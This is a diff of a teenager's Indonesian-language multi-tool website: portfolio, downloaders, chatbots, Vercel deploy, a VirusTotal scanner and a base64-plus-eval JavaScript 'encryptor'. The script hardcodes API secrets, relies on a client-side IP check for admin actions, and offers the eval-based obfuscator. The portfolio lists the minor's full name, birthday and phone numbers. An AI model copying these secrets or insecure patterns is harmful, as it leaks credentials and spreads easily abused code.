+      <input type="file" id="privateFile" multiple class="w-full p-2 rounded bg-slate-800 border border-slate-700">
+      <button onclick="uploadToGithub()" class="w-full bg-green-600 hover:bg-green-700 text-white py-2 rounded">⬆️ Upload Banyak</button>
+      <div id="privateFileList" class="space-y-2"></div>
+    </div>
+  </div>
+</section>
+<section id="encoderHtml" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl shadow border border-border max-w-2xl mx-auto">
+    <h1 class="text-2xl font-bold text-center text-cyan-400">🔒 OBINXYZOffc HTML Encoder</h1>
+
+    <!-- Upload File HTML -->
+    <div>
+      <label class="block mb-2 font-semibold">📂 Upload File HTML</label>
+      <input type="file" id="encFile" accept=".html"
+             class="w-full p-2 rounded bg-gray-800 text-white border border-gray-700">
+    </div>
+
+    <!-- Textarea Input HTML -->
+    <div>
+      <label class="block mb-2 font-semibold">✍️ Atau Tempel Kode HTML</label>
+      <textarea id="encText" rows="6" placeholder="<!DOCTYPE html>..."
+                class="w-full p-2 rounded bg-gray-800 text-white border border-gray-700"></textarea>
+    </div>
+
+    <!-- Tombol Encode -->
+    <button onclick="encodeHTMLBase64()" 
+            class="w-full py-2 px-4 bg-cyan-600 hover:bg-cyan-700 rounded text-white font-semibold">
+      🚀 Encode Sekarang
+    </button>
+
+    <!-- Hasil -->
+    <div id="encResult" class="mt-6 hidden bg-gray-900 text-white p-4 rounded-lg border border-gray-700 overflow-auto"></div>
+  </div>
+</section>
+<!-- Encode Hard JS Section -->
+<section class="hidden" id="encode">
+<div class="card max-w-2xl w-full p-6 rounded-xl shadow-lg space-y-4 bg-card border border-border">
+<h1 class="text-2xl font-bold text-center text-cyan-400">OBINXYZx JS Encryptor Hard</h1>
+<div>
+<label class="block font-semibold mb-2">📂 Upload File JavaScript</label>
+<input accept=".js" class="w-full p-2 rounded-md bg-slate-800 text-white border border-slate-700" id="fileInput" type="file"/>
+</div>
+<div class="flex flex-col sm:flex-row gap-4">
+<button class="flex-1 py-2 px-4 bg-cyan-600 text-white rounded hover:bg-cyan-700 font-semibold" onclick="encodeHard()">🔒 Encode Hard</button>
+<button class="flex-1 py-2 px-4 bg-emerald-500 text-black rounded hover:bg-emerald-600 font-semibold" onclick="downloadOutput()">💾 Download .js</button>
+</div>
+</div>
+</section>
+
+<section id="portofolio" class="space-y-6 hidden">
+  <div class="container mx-auto px-4 py-12 max-w-6xl text-white">
+    <header class="text-center mb-16">
+      <div class="flex justify-center mb-6">
+        <img src="https://files.catbox.moe/b767z4.png"
+             alt="Logo"
+             class="w-24 h-24 rounded-full object-cover border-4 border-indigo-500 floating">
+      </div>
+      <h1 class="text-4xl md:text-5xl font-bold mb-2 bg-gradient-to-r from-indigo-500 to-purple-600 bg-clip-text text-transparent">ROBIN A.S / atau dikenal OBINXYZ</h1>
+      <p class="text-lg text-gray-400 mb-4">Pelajar | Developer | Indonesia</p>
+      <div class="inline-block px-4 py-2 bg-indigo-900/50 rounded-full text-indigo-300">
+        <i class="fas fa-birthday-cake mr-2"></i>
+        <span id="birthdayCountdown">Loading...</span>
+      </div>
+    </header>
+
+    <section class="mb-16">
+      <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+        <h2 class="text-2xl font-semibold mb-4 text-indigo-400 flex items-center">
+          <i class="fas fa-user mr-3"></i> Tentang Saya
+        </h2>
+        <p class="mb-4 text-gray-300">
+          Halo! Nama saya OBINXYZ, seorang pelajar berusia <span id="age">16</span> tahun dari Indonesia. 
+          Saya memiliki passion di bidang pengembangan software dan senang mempelajari teknologi baru.
+        </p>
+        <p class="text-gray-300">
+          Saat ini saya fokus mengembangkan skill pemrograman dan berharap bisa menjadi developer profesional di masa depan.
+        </p>
+      </div>
+    </section>
+
+<section class="mb-16 section">
+  <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+    <h2 class="text-2xl font-semibold mb-6 text-indigo-400 flex items-center">
+      <i class="fas fa-code mr-3"></i> Skills & Kemampuan
+    </h2>
+    <div class="space-y-5">
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">JavaScript</span>
+          <span class="text-indigo-300" id="js-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="js-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">Java</span>
+          <span class="text-indigo-300" id="java-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="java-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">HTML</span>
+          <span class="text-indigo-300" id="html-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="html-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">CSS</span>
+          <span class="text-indigo-300" id="css-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="css-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">Python</span>
+          <span class="text-indigo-300" id="python-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="python-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">Sketchware</span>
+          <span class="text-indigo-300" id="sketchware-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="sketchware-bar"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="mb-16 section">
+  <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+    <h2 class="text-2xl font-semibold mb-6 text-indigo-400 flex items-center">
+      <i class="fas fa-address-book mr-3"></i> Kontak OBINXYZ
+    </h2>
+    <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+      <a href="https://wa.me/6285717602516" target="_blank" class="flex items-center p-4 bg-gray-700/50 hover:bg-gray-700 rounded-lg transition-colors duration-300">
+        <div class="bg-green-600 p-3 rounded-full mr-4">
+          <i class="fab fa-whatsapp text-white text-xl"></i>
+        </div>
+        <div>
+          <h3 class="font-medium">WhatsApp</h3>
+          <p class="text-sm text-gray-400"></p>
+        </div>
+      </a>
+      <a href="https://t.me/obinexyezet" target="_blank" class="flex items-center p-4 bg-gray-700/50 hover:bg-gray-700 rounded-lg transition-colors duration-300">
+        <div class="bg-blue-500 p-3 rounded-full mr-4">
+          <i class="fab fa-telegram text-white text-xl"></i>
+        </div>
+        <div>
+          <h3 class="font-medium">Telegram</h3>
+          <p class="text-sm text-gray-400">@obinexyezet</p>
+        </div>
+      </a>
+      <a href="https://www.tiktok.com/@obinxploit" target="_blank" class="flex items-center p-4 bg-gray-700/50 hover:bg-gray-700 rounded-lg transition-colors duration-300">
+        <div class="bg-black p-3 rounded-full mr-4">
+          <i class="fab fa-tiktok text-white text-xl"></i>
+        </div>
+        <div>
+          <h3 class="font-medium">TikTok</h3>
+          <p class="text-sm text-gray-400">@obinxploit</p>
+        </div>
+      </a>
+    </div>
+  </div>
+</section>
+              <section class="mb-16">
+      <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+        <h2 class="text-2xl font-semibold mb-6 text-indigo-400 flex items-center">
+          <i class="fas fa-heart mr-3"></i> My gweh🗿🗿
+        </h2>
+        <div class="flex flex-col md:flex-row gap-8 items-center">
+          <div class="waifu-card w-full md:w-1/3 bg-gray-700/50 rounded-xl overflow-hidden border border-gray-600/50">
+            <img src="https://files.catbox.moe/23jtt7.png" alt="" class="w-full h-64 object-cover">
+            <div class="p-4">
+              <h3 class="text-xl font-bold text-center text-indigo-300 mb-3">ROBIN ASQI SYAFUAN</h3>
+              <div class="grid grid-cols-2 gap-3 text-sm">
+                <div class="flex items-center"><i class="fas fa-birthday-cake mr-2 text-indigo-400"></i> <span>16th</span></div>
+                <div class="flex items-center"><i class="fas fa-calendar-day mr-2 text-indigo-400"></i> <span>25 januari</span></div>
+                <div class="flex items-center col-span-2"><i class="fas fa-palette mr-2 text-indigo-400"></i><span>agak hitam</span></div>
+              </div>
+            </div>
+          </div>
+          <div class="flex-1">
+            <h3 class="text-xl font-semibold mb-4 text-indigo-300">Tentang gweh🗿🗿</h3>
+            <p class="text-gray-300">Introvert pendiem, diem" mengejutkan gak terlalu baik kalo terlalu baik disakitin ea </p>
+          </div>
+        </div>
+      </div>
+    </section>
+    <footer class="text-center py-8">
+      <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+        <p class="text-xl mb-4">Terima kasih telah mampir di website gweh 🙏</p>
+        <div class="flex justify-center space-x-6 mb-4">
+          <a href="https://wa.me/62882005385080" target="_blank" class="text-gray-400 hover:text-green-500"><i class="fab fa-whatsapp text-2xl"></i></a>
+          <a href="https://t.me/Cyber_OBINXYZ" target="_blank" class="text-gray-400 hover:text-blue-400"><i class="fab fa-telegram text-2xl"></i></a>
+        </div>
+        <p class="text-sm text-gray-500">© 2025 OBINXYZ.OFFC • All rights reserved.</p>
+      </div>
+    </footer>
+  </div>
+</section>
+
+
+
+<section id="music" class="hidden space-y-6">
+  <h1 class="text-2xl font-bold">🎵 Cari Lagu</h1>
+
+  <!-- Search Lagu Spotify -->
+  <div class="bg-card p-6 rounded-xl border border-border space-y-4">
+    <p class="text-muted">Cari lagu dari Spotify, contoh: <i>Night Changes</i></p>
+    <input type="text" id="spotifyQuery" placeholder="Nama lagu di Spotify..." class="w-full p-3 rounded bg-bg border border-border text-white" />
+    <button onclick="searchSpotify()" class="bg-green-600 hover:bg-green-700 text-white w-full p-3 rounded font-bold">🔍 Cari Lagu Spotify</button>
+    <div id="spotifyResult" class="space-y-4"></div>
+  </div>
+
+  <!-- Search Lagu YouTube -->
+  <div class="bg-card p-6 rounded-xl border border-border space-y-4">
+    <p class="text-muted">Cari lagu dari YouTube, contoh: <i>blue yung kai</i></p>
+    <input type="text" id="laguQuery" placeholder="Nama lagu..." class="w-full p-3 rounded bg-bg border border-border text-white" />
+    <button onclick="cariLagu()" class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold">🔍 Cari & Putar</button>
+    <div id="laguResult" class="space-y-4"></div>
+  </div>
+</section>
+<section id="chatbotDeepSeek" class="hidden space-y-4">
+  <h1 class="text-2xl font-bold">🤖 OBINXYZ DeepSeek AI</h1>
+  <div class="bg-card rounded-xl border border-border flex flex-col h-[80vh] overflow-hidden">
+    <!-- Header -->
+    <div class="bg-slate-800 p-4 text-center font-bold">OBINXYZ DeepSeek AI</div>
+    
+    <!-- Chat Box -->
+    <div id="chatBoxDeepSeek" class="flex-1 p-4 overflow-y-auto space-y-2"></div>
+    
+    <!-- Input + Button -->
+    <div class="flex items-center p-3 bg-slate-900 w-full overflow-hidden rounded-b-xl">
+      <input id="userInputDeepSeek" 
+             type="text" 
+             placeholder="Ketik pesan..." 
+             onkeypress="handleEnterDeepSeek(event)" 
+             class="flex-1 p-2 rounded bg-slate-700 text-white border border-slate-600 focus:outline-none">
+      <button onclick="sendMessageDeepSeek()" 
+              class="ml-2 flex-shrink-0 w-12 h-12 bg-accent hover:bg-accent-hover text-white font-bold rounded flex items-center justify-center">
+        ➤
+      </button>
+    </div>
+  </div>
+</section>
+
+<section id="apkbuilder" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl border border-border max-w-xl mx-auto">
+    <h1 class="text-2xl font-bold text-center text-green-400">📲 Buat APK dari Website</h1>
+
+    <div class="space-y-3 mt-4">
+      <input id="apkUrl" type="url" placeholder="Masukkan URL Website (https://...)" class="w-full p-3 rounded bg-bg border border-border text-white" />
+      <input id="apkEmail" type="email" placeholder="Email kamu (buat notif)" class="w-full p-3 rounded bg-bg border border-border text-white" />
+      <input id="apkName" type="text" placeholder="Nama Aplikasi ex:OBINXYZapp" class="w-full p-3 rounded bg-bg border border-border text-white" />
+      <button onclick="buatAPKBaru()" class="w-full mt-3 p-3 bg-green-600 hover:bg-green-700 text-white font-bold rounded">🚀 Buat APK</button>
+    </div>
+
+<div id="apkProgress" class="mt-6 hidden text-center text-sm text-cyan-300 font-mono"></div>
+<div id="apkHasil" class="mt-4 hidden text-white space-y-3 text-sm"></div>
+  </div>
+</section>
+
+<!-- ===== TikTok Downloader SECTION ===== -->
+<section id="tiktok" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl border border-border text-white">
+    <h1 class="text-2xl font-bold text-cyan-400 mb-4 text-center">📥 TikTok Downloader by OBINXYZ</h1>
+
+    <!-- Input & Buttons for Download -->
+    <input type="text" id="tiktokUrl" placeholder="Masukkan URL TikTok..."
+      class="w-full p-3 rounded bg-bg border border-border mb-3 text-white">
+    <div class="grid grid-cols-2 gap-3">
+      <button onclick="downloadVideoTiktok()" class="bg-green-600 hover:bg-green-700 text-white py-2 rounded font-bold">⬇️ Download Video</button>
+      <button onclick="downloadAudioTiktok()" class="bg-blue-600 hover:bg-blue-700 text-white py-2 rounded font-bold">🎧 Download Audio</button>
+    </div>
+
+    <!-- Result Box -->
+    <div id="resultTiktok" class="mt-6 space-y-4"></div>
+
+    <hr class="my-6 border-border">
+
+    <!-- Search TikTok Section -->
+    <h2 class="text-xl font-semibold text-indigo-400">🔎 Cari Video TikTok</h2>
+    <input type="text" id="searchTiktokQuery" placeholder="Cari video TikTok..."
+      class="w-full p-3 rounded bg-bg border border-border mb-3 text-white">
+    <button onclick="searchTiktok()" class="bg-accent hover:bg-accent-hover text-black font-bold py-2 w-full rounded">🔍 Cari Video</button>
+
+    <div id="searchTiktokResults" class="mt-6 space-y-6"></div>
+  </div>
+</section>
+<!-- Get Code Section -->
+<section class="hidden space-y-6" id="getcode">
+<h1 class="text-2xl font-bold">📄 Get Website Code</h1>
+<input class="w-full p-3 rounded bg-bg border border-border text-white" id="urlInput" placeholder="Masukkan URL lengkap (https://...)" type="url">
+<button class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold" onclick="ambilWebsite()">🌐 Ambil Website</button>
+<div class="hidden space-y-4" id="previewArea">
+<div class="flex gap-4 flex-wrap">
+<button class="bg-indigo-600 text-white px-4 py-2 rounded" onclick="tampilkanPreview()">👁️ Preview</button>
+<button class="bg-yellow-600 text-white px-4 py-2 rounded" onclick="tampilkanKode()">📜 Lihat Kode</button>
+<button class="bg-slate-700 text-white px-4 py-2 rounded" onclick="salinKode()">📋 Salin</button>
+<button class="bg-green-600 text-white px-4 py-2 rounded" onclick="kirimTelegram()">🚀 Kirim ke Telegram</button>
+</div>
+<iframe class="w-full h-[500px] bg-white rounded hidden" id="previewFrame"></iframe>
+<pre class="w-full h-[500px] bg-black text-green-400 p-3 rounded overflow-auto hidden" id="kodeHTML"></pre>
+</div>
+</input></section>
+<!-- Deploy HTML Section -->
+<section class="hidden space-y-8" id="deploy">
+<div class="bg-card p-6 rounded-xl shadow space-y-4 border border-border">
+<input class="w-full p-3 rounded bg-bg border border-border" id="projectName" placeholder="Nama Project" type="text"/>
+<input accept=".html" class="w-full p-3 rounded bg-bg border border-border" id="htmlFile" type="file"/>
+<button class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold" onclick="deployHTML()">Deploy</button>
+<div class="flex gap-3 mt-2 hidden" id="deployActions">
+<button class="flex-1 bg-slate-700 text-white py-2 rounded" onclick="copyLink()">Salin Link</button>
+<button class="flex-1 bg-indigo-600 text-white py-2 rounded" onclick="viewSite()">Lihat Web</button>
+</div>
+</div>
+<div class="bg-card p-6 rounded-xl border border-border">
+<h2 class="text-lg font-semibold mb-3">📃 List Project</h2>
+<button class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold mb-3" onclick="listProjects()">Tampilkan</button>
+<div class="text-sm space-y-2" id="projectList"></div>
+</div>
+<div class="bg-card p-6 rounded-xl border border-border">
+<h2 class="text-lg font-semibold mb-2">🗑️ Hapus Project</h2>
+<select class="w-full p-3 rounded bg-bg border border-border mb-3" id="deleteProjectSelect">
+<option value="">Pilih Proyek untuk Dihapus</option>
+<!-- Proyek akan diisi melalui JavaScript -->
+</select>
+<button class="bg-red-600 hover:bg-red-700 text-white w-full p-3 rounded font-bold" onclick="deleteSelectedProject()">Hapus</button>
+</div>
+<div class="text-sm text-muted text-center mt-4" id="message"></div>
+</section>
+<section id="chatbot" class="hidden space-y-4">
+  <h1 class="text-2xl font-bold">🤖 OBINXYZ AI Assistant</h1>
+  <div class="bg-card rounded-xl border border-border flex flex-col h-[80vh] overflow-hidden">
+    <div class="bg-slate-800 p-4 text-center font-bold">OBINXYZ AI</div>
+    <div id="chatBox" class="flex-1 p-4 overflow-y-auto space-y-2"></div>
+    <div class="flex p-3 bg-slate-900">
+      <input id="userInput" type="text" placeholder="Ketik pesan..." onkeypress="handleEnter(event)" class="flex-1 p-2 rounded bg-slate-700 text-white mr-2 border border-slate-600">
+      <button onclick="sendMessage()" class="bg-accent hover:bg-accent-hover text-white px-4 py-2 rounded font-bold">➤</button>
+    </div>
+  </div>
+</section>
+<section class="hidden space-y-6" id="scan">
+<h1 class="text-2xl font-bold">🔍 Scan Phishing</h1>
+<div class="bg-card p-6 rounded-xl border border-border space-y-4">
+<input class="w-full p-3 rounded bg-bg border border-border text-white" id="scanUrl" placeholder="Masukkan URL untuk di-scan" type="url"/>
+<input class="w-full p-3 rounded bg-bg border border-border text-white" id="scanFile" type="file"/>
+<button class="bg-red-600 hover:bg-red-700 text-white w-full p-3 rounded font-bold" onclick="scanPhishing()">🚨 Scan Sekarang</button>
+<div class="text-sm text-white mt-4" id="scanResult"></div>
+</div>
+</section>
+</main>
+<script>
+    const vercel = 'XtZHUcWVg0uiB40DF7i0mv2A';
+    const adminIP = '180.254.67.23';
+    let lastEncodedCode = "";
+    let lastDeployedURL = "";
+
+    function toggleSidebar() {
+      const sidebar = document.getElementById('sidebar');
+      sidebar.classList.toggle('translate-x-full');
+      sidebar.classList.toggle('show');
+    }
+
+    function showSection(id) {
+      document.querySelectorAll('main > section').forEach(s => s.classList.add('hidden'));
+      document.getElementById(id).classList.remove('hidden');
+
+      // Tampilkan pemberitahuan jika menu Deploy dipilih
+      if (id === 'deploy') {
+        document.getElementById('notification').classList.remove('hidden');
+        setTimeout(() => {
+          document.getElementById('notification').classList.add('opacity-0');
+        }, 5000);
+      }
+    }
+
+    function closeNotification() {
+      document.getElementById('notification').classList.add('opacity-0');
+      setTimeout(() => {
+        document.getElementById('notification').classList.add('hidden');
+      }, 200);
+    }
+
+    async function generateHTML() {
+      const prompt = document.getElementById('prompt').value;
+      const resBox = document.getElementById('result');
+      if (!prompt) return swalError('⚠️ Prompt tidak boleh kosong.');
+      resBox.innerHTML = '⏳ Membuat HTML...';
+      try {
+        const query = encodeURIComponent(prompt + " jangan berikan respon lain selain kode html utuh");
+        const res = await fetch(`https://zell.web.id/ai/blackbox?text=${query}`);
+        const data = await res.json();
+        const htmlCode = data.result.match(/<!DOCTYPE html[\s\S]*<\/html>/i)?.[0];
+        if (!htmlCode) return resBox.innerHTML = '❌ HTML tidak valid.';
+        const rand = Math.floor(100000 + Math.random() * 900000);
+        const filename = `OBINXYZ${rand}.html`;
+        resBox.innerHTML = `
+          <h2 class='text-xl font-bold'>✅ HTML Siap Digunakan</h2>
+          <div class='flex flex-wrap gap-3 my-3'>
+            <button onclick="downloadFile('${filename}', \`${htmlCode}\`)" class='bg-green-600 text-white px-4 py-2 rounded'>🔽 Download</button>
+            <button onclick="togglePreview(\`${htmlCode}\`)" class='bg-indigo-600 text-white px-4 py-2 rounded'>👁️ Preview</button>
+            <button onclick="toggleSource(\`${htmlCode}\`)" class='bg-yellow-600 text-white px-4 py-2 rounded'>📜 Source</button>
+            <button onclick="copyCode(\`${htmlCode}\`)" class='bg-slate-700 text-white px-4 py-2 rounded'>📋 Salin</button>
+          </div>
+          <div id='previewBox' class='hidden w-full h-[500px]'><iframe id='previewIframe' class='w-full h-full'></iframe></div>
+          <textarea id='sourceBox' readonly class='hidden w-full h-80 bg-black text-green-400 p-3 rounded'></textarea>`;
+      } catch {
+        resBox.innerHTML = '❌ SORRY CUY,API NYA MOKAD.';
+      }
+    }
+
+    function downloadFile(name, content) {
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(new Blob([content], { type: 'text/html' }));
+      a.download = name;
+      a.click();
+    }
+
+    function togglePreview(code) {
+      const frame = document.getElementById('previewIframe');
+      document.getElementById('previewBox').classList.toggle('hidden');
+      frame.contentWindow.document.open();
+      frame.contentWindow.document.write(code);
+      frame.contentWindow.document.close();
+    }
+
+    function toggleSource(code) {
+      const box = document.getElementById('sourceBox');
+      box.classList.toggle('hidden');
+      box.value = code;
+    }
+
+
+    function copyCode(code) {
+      navigator.clipboard.writeText(code);
+      alert('✅ Disalin ke clipboard!');
+    }
+
+    async function deployHTML() {
+      const name = document.getElementById('projectName').value.toLowerCase().replace(/[^a-z0-9-_]/g, '');
+      const file = document.getElementById('htmlFile').files[0];
+      if (!file || !name) return swalError('❌ Lengkapi nama dan file!');
+      const buffer = await file.arrayBuffer();
+      const base64 = btoa(String.fromCharCode(...new Uint8Array(buffer)));
+      await fetch('https://api.vercel.com/v9/projects', {
+        method: 'POST',
+        headers: { Authorization: `Bearer ${vercel}`, 'Content-Type': 'application/json' },
+        body: JSON.stringify({ name })
+      });
+      const deploy = await fetch('https://api.vercel.com/v13/deployments', {
+        method: 'POST',
+        headers: { Authorization: `Bearer ${vercel}`, 'Content-Type': 'application/json' },
+        body: JSON.stringify({ name, project: name, target: 'production', files: [{ file: 'index.html', data: base64, encoding: 'base64' }] })
+      });
+      const data = await deploy.json();
+      lastDeployedURL = `https://${data.name}.vercel.app`;
+      document.getElementById('deployActions').style.display = 'flex';
+    }
+
+    function copyLink() {
+      navigator.clipboard.writeText(lastDeployedURL);
+    }
+
+    function viewSite() {
+      window.open(lastDeployedURL, '_blank');
+    }
+
+    async function listProjects() {
+      const res = await fetch('https://api.vercel.com/v9/projects', {
+        headers: { Authorization: `Bearer ${vercel}` }
+      });
+      const data = await res.json();
+      document.getElementById('projectList').innerHTML =
+        data.projects.map(p => `🔹 ${p.name} — <a class='underline' href='https://${p.name}.vercel.app' target='_blank'>${p.name}.vercel.app</a>`).join('<br>');
+      
+  
+      const deleteProjectSelect = document.getElementById('deleteProjectSelect');
+      deleteProjectSelect.innerHTML = '<option value="">Pilih Proyek untuk Dihapus</option>';
+      data.projects.forEach(p => {
+        const option = document.createElement('option');
+        option.value = p.name;
+        option.textContent = p.name;
+        deleteProjectSelect.appendChild(option);
+      });
+    }
+
+    async function deleteSelectedProject() {
+      const name = document.getElementById('deleteProjectSelect').value;
+      if (!name) return swalError("Pilih proyek yang ingin dihapus.");
+      
+      const ip = await (await fetch('https://api64.ipify.org?format=json')).json();
+      if (ip.ip !== adminIP) return document.getElementById('message').innerText = '❌ Akses ditolak Khusus OBINXYZ';
+      
+      const res = await fetch(`https://api.vercel.com/v9/projects/${name}`, {
+        method: 'DELETE',
+        headers: { Authorization: `Bearer ${vercel}` }
+      });
+      
+      document.getElementById('message').innerText =
+        res.status === 204 ? `✅ Project ${name} dihapus.` : `❌ Gagal hapus: ${res.status}`;
+      
+     
+      listProjects();
+    }
+
+    function encodeHard() {
+      const fileInput = document.getElementById('fileInput');
+      const file = fileInput.files[0];
+      if (!file) return swalError("Pilih file .js terlebih dahulu.");
+      const reader = new FileReader();
+      reader.onload = function(e) {
+        const code = e.target.result;
+        const base64 = btoa(unescape(encodeURIComponent(code)));
+        const obfuscated = `// Encoded Hard by OBINXYZ Official\n(function(){\n  const decode = Function("return decodeURIComponent(escape(atob('${base64}')))")();\n  eval(decode);\n})();`;
+        lastEncodedCode = obfuscated;
+        swalSuccess("Encode Hard berhasil!");
+      };
+      reader.readAsText(file);
+    }
+    async function scanPhishing() {
+  const fileInput = document.getElementById('scanFile').files[0];
+  const url = document.getElementById('scanUrl').value.trim();
+  const resultBox = document.getElementById('scanResult');
+  resultBox.innerHTML = '⏳ Memproses...';
+
+  try {
+    if (url) {
+      const res = await fetch('https://www.virustotal.com/api/v3/urls', {
+        method: 'POST',
+        headers: {
+          'x-apikey': 'ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af',
+          'Content-Type': 'application/x-www-form-urlencoded'
+        },
+        body: `url=${encodeURIComponent(url)}`
+      });
+      const { data } = await res.json();
+      const analysisId = data.id;
+      const analysis = await fetch(`https://www.virustotal.com/api/v3/analyses/${analysisId}`, {
+        headers: { 'x-apikey': 'ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af' }
+      });
+      const analysisResult = await analysis.json();
+      const stats = analysisResult.data.attributes.stats;
+      resultBox.innerHTML = `💡 Hasil Scan URL:<br>✅ Clean: ${stats.harmless}<br>⚠️ Dicurigai: ${stats.suspicious}<br>❌ Berbahaya: ${stats.malicious}`;
+    } else if (fileInput) {
+      const formData = new FormData();
+      formData.append("file", fileInput);
+      const upload = await fetch("https://www.virustotal.com/api/v3/files", {
+        method: "POST",
+        headers: { "x-apikey": "ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af" },
+        body: formData
+      });
+      const uploadData = await upload.json();
+      const fileId = uploadData.data.id;
+      const analysis = await fetch(`https://www.virustotal.com/api/v3/analyses/${fileId}`, {
+        headers: { "x-apikey": "ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af" }
+      });
+      const analysisData = await analysis.json();
+      const stats = analysisData.data.attributes.stats;
+      resultBox.innerHTML = `📄 Hasil Scan File:<br>✅ Clean: ${stats.harmless}<br>⚠️ Dicurigai: ${stats.suspicious}<br>❌ Berbahaya: ${stats.malicious}`;
+    } else {
+      swalError("Masukkan URL atau file untuk dipindai!");
+    }
+  } catch (e) {
+    swalError("Apikey VirusTotal Gw Mokad.");
+    console.error(e);
+  }
+}
+
+    function downloadOutput() {
+      if (!lastEncodedCode) return swalError("Belum ada hasil encode.");
+      const blob = new Blob([lastEncodedCode], { type: 'text/javascript' });
+      const link = document.createElement('a');
+      link.href = URL.createObjectURL(blob);
+      link.download = 'message-encoded.js';
+      link.click();
+      swalSuccess("File berhasil diunduh!");
+    }
+
+    function swalSuccess(message) {
+      Swal.fire({ icon: "success", title: "Berhasil!", text: message, timer: 2500, showConfirmButton: false });
+    }
+
+    function swalError(message) {
+      Swal.fire({ icon: "error", title: "Oops!", text: message, timer: 3000, showConfirmButton: false });
+    }
+    let htmlCache = '';
+let currentURL = '';
+
+async function ambilWebsite() {
+  const url = document.getElementById('urlInput').value.trim();
+  currentURL = url;
+  if (!url.startsWith("http")) {
+    return swalError("Gunakan URL valid diawali http/https");
+  }
+
+  const proxy = "https://api.allorigins.win/raw?url=" + encodeURIComponent(url);
+
+  try {
+    const res = await fetch(proxy);
+    if (!res.ok) throw new Error("Gagal mengambil website.");
+    const html = await res.text();
+    htmlCache = html;
+    document.getElementById('previewArea').classList.remove('hidden');
+    tampilkanPreview();
+    swalSuccess("Berhasil mengambil website.");
+  } catch (e) {
+    swalError("Gagal: " + e.message);
+  }
+}
+
+function tampilkanPreview() {
+  const frame = document.getElementById('previewFrame');
+  document.getElementById('previewFrame').classList.remove('hidden');
+  document.getElementById('kodeHTML').classList.add('hidden');
+  frame.srcdoc = htmlCache;
+}
+
+function tampilkanKode() {
+  const codeBox = document.getElementById('kodeHTML');
+  codeBox.classList.remove('hidden');
+  document.getElementById('previewFrame').classList.add('hidden');
+  codeBox.textContent = htmlCache;
+}
+
+function salinKode() {
+  if (!htmlCache) return swalError("Belum ada kode untuk disalin.");
+  navigator.clipboard.writeText(htmlCache)
+    .then(() => swalSuccess("Kode berhasil disalin!"))
+    .catch(() => swalError("Gagal menyalin kode."));
+}
+async function cariLagu() {
+  const query = document.getElementById('laguQuery').value.trim();
+  const resultDiv = document.getElementById('laguResult');
+  resultDiv.innerHTML = '';
+
+  if (!query) {
+    Swal.fire('Gagal', 'Ketik nama lagu terlebih dahulu!', 'warning');
+    return;
+  }
+
+  Swal.fire({
+    title: 'Mencari...',
+    text: 'Sedang mencari lagu, tunggu sebentar...',
+    allowOutsideClick: false,
+    didOpen: () => {
+      Swal.showLoading();
+    }
+  });
+
+  try {
+    const res = await fetch(`https://ochinpo-helper.hf.space/yt?query=${encodeURIComponent(query)}`);
+    const data = await res.json();
+    Swal.close();
+
+    if (!data.result || !data.result.download || !data.result.download.audio) {
+      Swal.fire('Tidak Ditemukan', 'Lagu tidak ditemukan.', 'error');
+      return;
+    }
+
+    const audioUrl = data.result.download.audio;
+
+    Swal.fire('Berhasil', 'Lagu berhasil ditemukan!', 'success');
+
+    resultDiv.innerHTML = `
+      <div class="space-y-3">
+        <h3 class="text-lg font-semibold text-green-400">✅ Lagu ditemukan</h3>
+        <audio controls autoplay class="w-full rounded border border-border">
+          <source src="${audioUrl}" type="audio/mpeg" />
+          Browser tidak mendukung audio.
+        </audio>
+        <a href="${audioUrl}" download="lagu.mp3">
+          <button class="bg-green-600 hover:bg-green-700 text-white w-full py-2 rounded font-bold">⬇️ Download MP3</button>
+        </a>
+      </div>
+    `;
+  } catch (error) {
